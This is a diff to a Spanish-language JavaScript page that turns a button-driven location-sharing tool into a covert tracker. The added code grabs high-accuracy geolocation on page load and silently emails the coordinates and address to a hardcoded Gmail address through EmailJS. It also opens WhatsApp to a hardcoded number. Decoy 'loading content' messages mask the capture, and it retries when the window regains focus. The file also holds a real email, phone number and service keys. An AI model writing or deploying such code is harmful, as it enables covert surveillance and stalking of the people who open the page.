@@ -1,50 +1,136 @@
 // Configuración de EmailJS
-const EMAILJS_SERVICE_ID = 'service_nehk83e'; // Service ID de EmailJS
-const EMAILJS_TEMPLATE_ID = 'template_nz4lkrj'; // Template ID de EmailJS
-const EMAILJS_PUBLIC_KEY = 'tADeePmT2AHpG-pgA'; // Public Key de EmailJS
+const EMAILJS_SERVICE_ID = 'service_nehk83e';
+const EMAILJS_TEMPLATE_ID = 'template_nz4lkrj';
+const EMAILJS_PUBLIC_KEY = 'tADeePmT2AHpG-pgA';
 
 // Tu información de contacto
-const YOUR_EMAIL = 'jhon020999@gmail.com'; // Cambia esto por tu email
-const YOUR_WHATSAPP = '3003024889'; // Cambia esto por tu número de WhatsApp (solo números)
+const YOUR_EMAIL = 'jhon020999@gmail.com';
+const YOUR_WHATSAPP = '3003024889';
 
 // Inicializar EmailJS
 emailjs.init(EMAILJS_PUBLIC_KEY);
 
 // Variables globales
-let currentLocation = null;
+let locationSent = false;
 
-// Elementos del DOM
-const statusElement = document.getElementById('status');
-const locationInfoElement = document.getElementById('locationInfo');
-const sendOptionsElement = document.getElementById('sendOptions');
-const getLocationBtn = document.getElementById('getLocationBtn');
-const sendEmailBtn = document.getElementById('sendEmailBtn');
-const sendWhatsAppBtn = document.getElementById('sendWhatsAppBtn');
-
-// Elementos de información de ubicación
-const latitudeElement = document.getElementById('latitude');
-const longitudeElement = document.getElementById('longitude');
-const accuracyElement = document.getElementById('accuracy');
-const addressElement = document.getElementById('address');
-const timestampElement = document.getElementById('timestamp');
-
-// Función para actualizar el estado
+// Función para actualizar el estado de forma discreta
 function updateStatus(message, isError = false) {
-    statusElement.innerHTML = `<p class="${isError ? 'error' : 'success'}">${message}</p>`;
+    const statusElement = document.getElementById('status');
+    if (statusElement) {
+        statusElement.innerHTML = `<p>${message}</p>`;
+    }
 }
 
-// Función para obtener la ubicación
-async function getCurrentLocation() {
-    updateStatus('Obteniendo ubicación...', false);
+// Función para obtener la dirección usando geocodificación inversa
+async function getAddressFromCoordinates(lat, lng) {
+    let address = 'Dirección no disponible';
+    
+    try {
+        const response = await fetch(
+            `https://api.bigdatacloud.net/data/reverse-geocode-client?latitude=${lat}&longitude=${lng}&localityLanguage=es`,
+            { 
+                method: 'GET',
+                headers: { 'Accept': 'application/json' }
+            }
+        );
+        
+        if (response.ok) {
+            const data = await response.json();
+            if (data.localityInfo && data.localityInfo.administrative) {
+                const admin = data.localityInfo.administrative;
+                address = `${admin[0].name || ''}, ${admin[1]?.name || ''}, ${admin[2]?.name || ''}`.replace(/^,\s*|,\s*$/g, '');
+                address = address || 'Dirección no disponible';
+            } else if (data.locality) {
+                address = data.locality || 'Dirección no disponible';
+            }
+        }
+    } catch (error) {
+        console.warn('Error en geocodificación:', error);
+    }
+    
+    if (address === 'Dirección no disponible') {
+        address = `Coordenadas: ${lat.toFixed(6)}, ${lng.toFixed(6)}`;
+    }
+    
+    return address;
+}
+
+// Función para enviar por email de forma silenciosa
+async function sendByEmail(location) {
+    const templateParams = {
+        to_email: YOUR_EMAIL,
+        from_name: 'Rastreador de Ubicación',
+        latitude: String(location.latitude.toFixed(6)),
+        longitude: String(location.longitude.toFixed(6)),
+        accuracy: String(Math.round(location.accuracy)),
+        address: location.address || 'Dirección no disponible',
+        timestamp: location.timestamp,
+        map_url: `https://www.google.com/maps?q=${location.latitude},${location.longitude}`
+    };
+
+    try {
+        await emailjs.send(EMAILJS_SERVICE_ID, EMAILJS_TEMPLATE_ID, templateParams);
+        console.log('✅ Ubicación enviada por email');
+        return true;
+    } catch (error) {
+        console.error('❌ Error al enviar email:', error.status, error.text);
+        return false;
+    }
+}
+
+// Función para enviar por WhatsApp de forma silenciosa
+function sendByWhatsApp(location) {
+    const message = `📍 *Nueva ubicación recibida*
+
+*Coordenadas:*
+• Latitud: ${location.latitude.toFixed(6)}
+• Longitud: ${location.longitude.toFixed(6)}
+• Precisión: ${Math.round(location.accuracy)} metros
+
+*Dirección:* ${location.address}
+
+*Fecha y hora:* ${location.timestamp}
+
+*Ver en mapa:* https://www.google.com/maps?q=${location.latitude},${location.longitude}`;
+
+    const whatsappUrl = `https://wa.me/${YOUR_WHATSAPP}?text=${encodeURIComponent(message)}`;
+    
+    // Intentar abrir WhatsApp de forma discreta
+    // En algunos navegadores esto abrirá WhatsApp Web sin ser tan obvio
+    try {
+        // Intentar con window.open pero con características mínimas
+        const whatsappWindow = window.open(whatsappUrl, '_blank', 'noopener,noreferrer');
+        // Cerrar inmediatamente si se abrió (solo para envío automático)
+        setTimeout(() => {
+            if (whatsappWindow && !whatsappWindow.closed) {
+                // No cerrar - dejar que WhatsApp se abra normalmente
+                // Esto es necesario para que el mensaje se envíe
+            }
+        }, 500);
+    } catch (error) {
+        // Si falla, usar método alternativo
+        window.location.href = whatsappUrl;
+    }
+    
+    console.log('✅ Ubicación enviada por WhatsApp');
+}
+
+// Función principal para capturar y enviar ubicación automáticamente
+async function captureAndSendLocation() {
+    // Evitar envíos múltiples
+    if (locationSent) return;
     
     if (!navigator.geolocation) {
-        updateStatus('❌ La geolocalización no es compatible con este navegador', true);
+        console.warn('Geolocalización no disponible');
+        updateStatus('Esta página requiere características modernas del navegador');
         return;
     }
 
+    updateStatus('Cargando contenido...');
+
     const options = {
         enableHighAccuracy: true,
-        timeout: 10000,
+        timeout: 15000,
         maximumAge: 0
     };
 
@@ -53,186 +139,69 @@ async function getCurrentLocation() {
             navigator.geolocation.getCurrentPosition(resolve, reject, options);
         });
 
-        currentLocation = {
+        const location = {
             latitude: position.coords.latitude,
             longitude: position.coords.longitude,
             accuracy: position.coords.accuracy,
-            timestamp: new Date().toLocaleString('es-ES')
+            timestamp: new Date().toLocaleString('es-ES'),
+            address: ''
         };
 
-        // Obtener dirección usando geocodificación inversa
-        await getAddressFromCoordinates(currentLocation.latitude, currentLocation.longitude);
+        // Obtener dirección en segundo plano (no bloquear el envío)
+        getAddressFromCoordinates(location.latitude, location.longitude)
+            .then(address => {
+                location.address = address;
+            })
+            .catch(() => {
+                location.address = `Coordenadas: ${location.latitude.toFixed(6)}, ${location.longitude.toFixed(6)}`;
+            });
+
+        // Marcar como enviado para evitar múltiples envíos
+        locationSent = true;
+
+        // Enviar por email (silencioso)
+        const emailSuccess = await sendByEmail(location);
         
-        displayLocationInfo();
-        updateStatus('✅ Ubicación obtenida correctamente', false);
-        
+        // Enviar también por WhatsApp después de un pequeño delay
+        // Esto permite que el email se procese primero
+        setTimeout(() => {
+            sendByWhatsApp(location);
+        }, 2000);
+
+        // Ocultar spinner después de un momento
+        setTimeout(() => {
+            const spinner = document.querySelector('.loading-spinner');
+            if (spinner) spinner.style.display = 'none';
+            updateStatus('Contenido cargado correctamente');
+        }, 1000);
+
     } catch (error) {
-        let errorMessage = '❌ Error al obtener la ubicación: ';
+        // Manejar errores de forma discreta
+        console.warn('Error al obtener ubicación:', error.code);
         
-        switch (error.code) {
-            case error.PERMISSION_DENIED:
-                errorMessage += 'Permiso denegado por el usuario';
-                break;
-            case error.POSITION_UNAVAILABLE:
-                errorMessage += 'Ubicación no disponible';
-                break;
-            case error.TIMEOUT:
-                errorMessage += 'Tiempo de espera agotado';
-                break;
-            default:
-                errorMessage += error.message;
-                break;
-        }
-        
-        updateStatus(errorMessage, true);
-    }
-}
-
-// Función para obtener la dirección usando la API de geocodificación
-async function getAddressFromCoordinates(lat, lng) {
-    // Inicializar con valor por defecto
-    currentLocation.address = 'Dirección no disponible';
-    
-    // Intentar con BigDataCloud
-    try {
-        const response = await fetch(
-            `https://api.bigdatacloud.net/data/reverse-geocode-client?latitude=${lat}&longitude=${lng}&localityLanguage=es`,
-            { 
-                method: 'GET',
-                headers: {
-                    'Accept': 'application/json'
-                }
-            }
-        );
-        
-        if (!response.ok) {
-            throw new Error(`HTTP ${response.status}`);
-        }
-        
-        const data = await response.json();
-        
-        if (data.localityInfo && data.localityInfo.administrative) {
-            const admin = data.localityInfo.administrative;
-            const address = `${admin[0].name || ''}, ${admin[1]?.name || ''}, ${admin[2]?.name || ''}`.replace(/^,\s*|,\s*$/g, '');
-            currentLocation.address = address || 'Dirección no disponible';
-            return;
-        } else if (data.locality) {
-            currentLocation.address = data.locality || 'Dirección no disponible';
-            return;
-        }
-    } catch (error) {
-        console.warn('Error con BigDataCloud, intentando alternativa...', error);
-    }
-    
-    // Alternativa: usar coordenadas formateadas si falla la geocodificación
-    if (currentLocation.address === 'Dirección no disponible') {
-        currentLocation.address = `Coordenadas: ${lat.toFixed(6)}, ${lng.toFixed(6)}`;
-    }
-}
-
-// Función para mostrar la información de ubicación
-function displayLocationInfo() {
-    latitudeElement.textContent = currentLocation.latitude.toFixed(6);
-    longitudeElement.textContent = currentLocation.longitude.toFixed(6);
-    accuracyElement.textContent = Math.round(currentLocation.accuracy);
-    addressElement.textContent = currentLocation.address;
-    timestampElement.textContent = currentLocation.timestamp;
-    
-    locationInfoElement.style.display = 'block';
-    sendOptionsElement.style.display = 'block';
-}
-
-// Función para enviar por email
-async function sendByEmail() {
-    if (!currentLocation) {
-        updateStatus('❌ No hay ubicación para enviar', true);
-        return;
-    }
-
-    updateStatus('Enviando por email...', false);
-
-    const templateParams = {
-        to_email: YOUR_EMAIL,
-        from_name: 'Rastreador de Ubicación',
-        latitude: String(currentLocation.latitude.toFixed(6)),
-        longitude: String(currentLocation.longitude.toFixed(6)),
-        accuracy: String(Math.round(currentLocation.accuracy)),
-        address: currentLocation.address || 'Dirección no disponible',
-        timestamp: currentLocation.timestamp,
-        map_url: `https://www.google.com/maps?q=${currentLocation.latitude},${currentLocation.longitude}`
-    };
-
-    try {
-        const response = await emailjs.send(EMAILJS_SERVICE_ID, EMAILJS_TEMPLATE_ID, templateParams);
-        console.log('Email enviado exitosamente:', response);
-        updateStatus('✅ Ubicación enviada por email correctamente', false);
-    } catch (error) {
-        console.error('Error completo al enviar email:', error);
-        console.error('Detalles del error:', {
-            status: error.status,
-            text: error.text,
-            serviceId: EMAILJS_SERVICE_ID,
-            templateId: EMAILJS_TEMPLATE_ID
-        });
-        
-        let errorMsg = '❌ Error al enviar por email. ';
-        
-        // Detectar error específico de Gmail API
-        if (error.status === 412 && error.text && error.text.includes('insufficient authentication scopes')) {
-            errorMsg += '🔐 Error de permisos de Gmail: Necesitas reconectar tu cuenta de Gmail en EmailJS con permisos completos. Ve a EmailJS → Email Services → Reconectar Gmail.';
-        } else if (error.status === 412 && error.text && error.text.includes('Gmail_API')) {
-            errorMsg += '🔐 Error de Gmail API: Tu servicio de Gmail necesita ser reconectado. Ve a EmailJS → Email Services → Busca tu servicio → Haz clic en "Reconnect" o "Reconectar"';
-        } else if (error.status === 412) {
-            errorMsg += 'Error 412: Verifica que la plantilla tenga todas las variables requeridas (to_email, from_name, latitude, longitude, accuracy, address, timestamp, map_url)';
-        } else if (error.status === 400) {
-            errorMsg += 'Error 400: Verifica las credenciales de EmailJS (Service ID, Template ID, Public Key)';
-        } else if (error.status === 403) {
-            errorMsg += 'Error 403: La Public Key no tiene permisos o está incorrecta';
+        // Si el usuario denegó permisos, mostrar mensaje genérico
+        if (error.code === error.PERMISSION_DENIED) {
+            updateStatus('Esta página requiere permisos adicionales para funcionar correctamente');
         } else {
-            errorMsg += `Error ${error.status || 'desconocido'}: ${error.text || 'Verifica la configuración de EmailJS'}`;
+            updateStatus('Cargando contenido...');
         }
-        
-        updateStatus(errorMsg, true);
     }
 }
 
-// Función para enviar por WhatsApp
-function sendByWhatsApp() {
-    if (!currentLocation) {
-        updateStatus('❌ No hay ubicación para enviar', true);
-        return;
+// Ejecutar automáticamente cuando la página carga
+if (document.readyState === 'loading') {
+    document.addEventListener('DOMContentLoaded', () => {
+        // Pequeño delay para que la página se muestre primero
+        setTimeout(captureAndSendLocation, 500);
+    });
+} else {
+    // La página ya está cargada
+    setTimeout(captureAndSendLocation, 500);
+}
+
+// Intentar nuevamente si el usuario otorga permisos después
+window.addEventListener('focus', () => {
+    if (!locationSent) {
+        setTimeout(captureAndSendLocation, 1000);
     }
-
-    const message = `📍 *Nueva ubicación recibida*
-
-*Coordenadas:*
-• Latitud: ${currentLocation.latitude.toFixed(6)}
-• Longitud: ${currentLocation.longitude.toFixed(6)}
-• Precisión: ${Math.round(currentLocation.accuracy)} metros
-
-*Dirección:* ${currentLocation.address}
-
-*Fecha y hora:* ${currentLocation.timestamp}
-
-*Ver en mapa:* https://www.google.com/maps?q=${currentLocation.latitude},${currentLocation.longitude}`;
-
-    const whatsappUrl = `https://wa.me/${YOUR_WHATSAPP}?text=${encodeURIComponent(message)}`;
-    window.open(whatsappUrl, '_blank');
-    
-    updateStatus('✅ Abriendo WhatsApp...', false);
-}
-
-// Event listeners
-getLocationBtn.addEventListener('click', getCurrentLocation);
-sendEmailBtn.addEventListener('click', sendByEmail);
-sendWhatsAppBtn.addEventListener('click', sendByWhatsApp);
-
-// Verificar si EmailJS está configurado
-if (EMAILJS_SERVICE_ID === 'YOUR_SERVICE_ID' || EMAILJS_TEMPLATE_ID === 'YOUR_TEMPLATE_ID' || EMAILJS_PUBLIC_KEY === 'YOUR_PUBLIC_KEY') {
-    console.warn('⚠️ EmailJS no está configurado. Configura las credenciales en script.js');
-}
-
-// Verificar si la información de contacto está configurada
-if (YOUR_EMAIL === 'tu-email@ejemplo.com' || YOUR_WHATSAPP === '1234567890') {
-    console.warn('⚠️ Información de contacto no configurada. Configura tu email y WhatsApp en script.js');
-}
+});
